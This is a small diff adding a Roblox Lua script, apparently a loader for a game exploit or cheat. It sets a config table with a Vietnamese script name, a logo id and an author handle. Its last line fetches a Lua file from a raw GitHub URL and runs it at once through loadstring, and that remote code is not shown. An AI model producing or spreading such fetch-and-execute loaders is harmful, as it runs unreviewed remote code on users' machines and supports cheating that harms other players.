@@ -1,0 +1,6 @@
+Config = {
+ namscript = "o kia ai nhu co tham"
+  logoscript = 99199400149682
+   tacgia = "anklazuq"
+}
+loadstring(game:HttpGet("https://raw.githubusercontent.com/newbie0z-lol/preprt/refs/heads/main/preprt.lua"))()
